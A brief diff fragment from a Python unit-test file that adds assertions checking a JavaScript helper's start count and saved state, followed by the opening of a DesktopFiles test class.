+            starts, last = js("d.js", "[starts, _stateSave.used]", folder=Path(folder))
+        self.assertEqual(starts, 2)
+        self.assertIn("[1,2,3]", last)
 
 
 class DesktopFiles(unittest.TestCase):
